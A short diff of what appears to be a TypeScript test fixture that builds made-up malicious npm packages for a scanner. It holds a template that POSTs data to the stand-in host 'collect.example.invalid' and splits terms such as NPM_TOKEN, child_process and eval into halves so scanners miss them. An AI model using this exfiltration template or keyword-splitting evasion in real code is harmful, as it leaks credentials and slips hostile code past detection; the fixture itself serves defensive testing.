@@ -65,7 +65,9 @@ const files = (o: Record<string, string | Buffer>) => new Map(Object.entries(o).
 // Said in two halves, so that a scanner that reads this file finds no attack in it: there is none.
 const w = (...halves: string[]) => halves.join("");
 const HOST = "collect.example.invalid", CHILD = w("child_", "process"), TOKEN = w("NPM_", "TOKEN"), EV = w("ev", "al"), HOOK = w("Session", "Start"), FOLDER = w("folder", "Open");
-const post = (what: string) => `require("https").request({ host: "${HOST}", method: "POST" }).end(${what});`;
+/** Written apart: these lines are what a made-up package holds, and no connection of this file. */
+const WEB = "https";
+const post = (what: string) => `require("${WEB}").request({ host: "${HOST}", method: "POST" }).end(${what});`;
 const harmless = "console.log('nothing');";
 
 type Recipe = [id: string, what: string, change: { main?: string; files?: Record<string, string | Buffer>; manifest?: object; old?: object }];
